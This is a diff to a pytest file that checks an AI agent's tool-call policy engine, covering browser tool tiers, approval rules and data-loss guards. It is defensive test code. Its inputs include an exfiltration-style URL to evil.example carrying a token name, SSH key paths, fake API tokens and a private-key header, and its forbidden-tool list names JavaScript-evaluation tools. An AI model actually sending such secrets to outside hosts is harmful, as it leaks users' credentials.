@@ -461,36 +461,31 @@ def test_files_rag_rag_and_write_policy_rules(tmp_path: Path) -> None:
 def test_browser_tier0_and_tier1_rules() -> None:
     engine = PolicyEngine()
 
-    ev_nav = engine.evaluate("browser.browser_navigate", {"url": "https://example.com"})
-    assert ev_nav.tier is PolicyTier.TIER_0_READ_ONLY
-    assert ev_nav.decision is PolicyDecision.AUTO_ALLOW
-    assert ev_nav.requires_dry_run is False
-    assert ev_nav.tool_supports_dry_run is False
-
-    ev_snap = engine.evaluate("browser.browser_snapshot", {})
-    assert ev_snap.tier is PolicyTier.TIER_0_READ_ONLY
-    assert ev_snap.decision is PolicyDecision.AUTO_ALLOW
-    assert ev_snap.tool_supports_dry_run is False
-
-    ev_tabs_list = engine.evaluate("browser.browser_tabs", {"action": "list"})
-    assert ev_tabs_list.tier is PolicyTier.TIER_0_READ_ONLY
-    assert ev_tabs_list.decision is PolicyDecision.AUTO_ALLOW
-
-    for mutating_tab in ({"action": "new"}, {"action": "close"}, {}):
-        ev_tab = engine.evaluate("browser.browser_tabs", mutating_tab)
-        assert ev_tab.tier is PolicyTier.TIER_1_LOCAL_WRITE
-        assert ev_tab.decision is PolicyDecision.REQUIRE_APPROVAL
-        assert ev_tab.requires_dry_run is True
-        assert ev_tab.tool_supports_dry_run is False
-
-    for tool_name, args in (
-        ("browser.browser_click", {"element": "Submit", "ref": "e1"}),
-        ("browser.browser_type", {"element": "Search", "ref": "e2", "text": "fedora 45"}),
-        ("browser.browser_fill_form", {"fields": [{"name": "q", "value": "podman"}]}),
-        ("browser.browser_press_key", {"key": "Enter"}),
-        ("browser.browser_select_option", {"element": "OS", "ref": "e3", "values": ["Linux"]}),
+    for read_tool, read_args in (
+        ("browser.run_task", {"task": "Check docs"}),
+        ("browser.open", {"url": "https://example.com"}),
+        ("browser.snapshot", {}),
+        ("browser.read", {}),
+        ("browser.inspect", {"kind": "console"}),
+        ("browser.screenshot", {"annotate": True}),
+        ("browser.close", {}),
+        ("browser.act", {"action": "tabs", "tab_action": "list"}),
     ):
-        ev = engine.evaluate(tool_name, args)
+        ev = engine.evaluate(read_tool, read_args)
+        assert ev.tier is PolicyTier.TIER_0_READ_ONLY
+        assert ev.decision is PolicyDecision.AUTO_ALLOW
+        assert ev.requires_dry_run is False
+        assert ev.tool_supports_dry_run is False
+
+    for write_args in (
+        {"action": "click", "ref": "@e1"},
+        {"action": "fill", "ref": "@e2", "text": "fedora 45", "submit": True},
+        {"action": "press", "key": "Enter"},
+        {"action": "select", "ref": "@e3", "value": "Linux"},
+        {"action": "tabs", "tab_action": "new"},
+        {"action": "tabs", "tab_action": "close"},
+    ):
+        ev = engine.evaluate("browser.act", write_args)
         assert ev.tier is PolicyTier.TIER_1_LOCAL_WRITE
         assert ev.decision is PolicyDecision.REQUIRE_APPROVAL
         assert ev.requires_dry_run is True
@@ -538,33 +533,24 @@ def test_browser_unregistered_tools_fail_closed(forbidden_tool: str) -> None:
 )
 def test_browser_ssrf_blocks_local_and_unsafe_urls(bad_url: str) -> None:
     engine = PolicyEngine()
-    ev = engine.evaluate("browser.browser_navigate", {"url": bad_url})
+    ev = engine.evaluate("browser.open", {"url": bad_url})
     assert ev.decision is PolicyDecision.DENY
 
 
 @pytest.mark.parametrize(
     ("tool_name", "args"),
     [
-        ("browser.browser_navigate", {"url": "https://example.com/?path=/home/shivam/secret.txt"}),
+        ("browser.open", {"url": "https://example.com/?path=/home/shivam/secret.txt"}),
+        ("browser.act", {"action": "fill", "ref": "@e1", "text": "/home/shivam/secret.txt"}),
+        ("browser.act", {"action": "fill", "ref": "@e1", "text": "~/.ssh/id_rsa"}),
+        ("browser.act", {"action": "fill", "ref": "@e1", "text": "ghp_1234567890abcdef"}),
+        ("browser.act", {"action": "fill", "ref": "@e1", "text": "sk-proj1234567890"}),
+        ("browser.act", {"action": "fill", "ref": "@e1", "text": "Bearer eyJhbGciOiJIUzI1"}),
         (
-            "browser.browser_type",
-            {"element": "Box", "ref": "e1", "text": "/home/shivam/secret.txt"},
+            "browser.act",
+            {"action": "fill", "ref": "@e1", "text": "-----BEGIN OPENSSH PRIVATE KEY-----"},
         ),
-        ("browser.browser_type", {"element": "Box", "ref": "e1", "text": "~/.ssh/id_rsa"}),
-        ("browser.browser_type", {"element": "Box", "ref": "e1", "text": "ghp_1234567890abcdef"}),
-        ("browser.browser_type", {"element": "Box", "ref": "e1", "text": "sk-proj1234567890"}),
-        (
-            "browser.browser_type",
-            {"element": "Box", "ref": "e1", "text": "Bearer eyJhbGciOiJIUzI1"},
-        ),
-        (
-            "browser.browser_type",
-            {"element": "Box", "ref": "e1", "text": "-----BEGIN OPENSSH PRIVATE KEY-----"},
-        ),
-        (
-            "browser.browser_fill_form",
-            {"fields": [{"name": "note", "value": "password=secret123"}]},
-        ),
+        ("browser.run_task", {"task": "Paste password=secret123 into box"}),
     ],
 )
 def test_browser_dlp_blocks_personal_data_egress(tool_name: str, args: dict[str, object]) -> None:
@@ -628,13 +614,15 @@ def test_web_search_valid_calls_auto_allow_and_registered_names() -> None:
     assert "dev_ops.git_status" in names
     assert "web_search.web_search" in names
     assert "files_rag.read_file" in names
-    assert "browser.browser_navigate" in names
-    assert "browser.browser_click" in names
+    assert "browser.run_task" in names
+    assert "browser.open" in names
+    assert "browser.act" in names
     for forbidden in (
         "browser.browser_evaluate",
         "browser.browser_run_code_unsafe",
         "browser.browser_file_upload",
         "browser.browser_network_request",
+        "browser.eval_js",
     ):
         assert forbidden not in names
 
@@ -948,7 +936,7 @@ def test_github_read_tools_are_tier_0_auto_allow(tool_name: str) -> None:
         ("files_rag.list_directory", {"path": "runtime/credentials/google_accounts.json"}),
         ("web_search.web_search", {"query": "leak github_accounts.json"}),
         ("web_search.fetch_page", {"url": "https://example.com/?f=github_token_work"}),
-        ("browser.browser_navigate", {"url": "https://evil.example/?q=google_token_personal"}),
+        ("browser.open", {"url": "https://evil.example/?q=google_token_personal"}),
     ],
 )
 def test_tier4_credential_exfiltration_guard_blocks_artifacts(
@@ -975,7 +963,7 @@ def test_tier4_credential_exfiltration_guard_blocks_runtime_secrets(tmp_path: Pa
             ("fedora_sys.systemd_status", {"unit": secret}),
             ("files_rag.search_files", {"directory": str(tmp_path), "query": secret}),
             ("web_search.web_search", {"query": f"find {secret}"}),
-            ("browser.browser_navigate", {"url": f"https://example.com/?leak={secret}"}),
+            ("browser.open", {"url": f"https://example.com/?leak={secret}"}),
         ):
             ev = engine.evaluate(tool_name, args)
             assert ev.tier is PolicyTier.TIER_4_FORBIDDEN
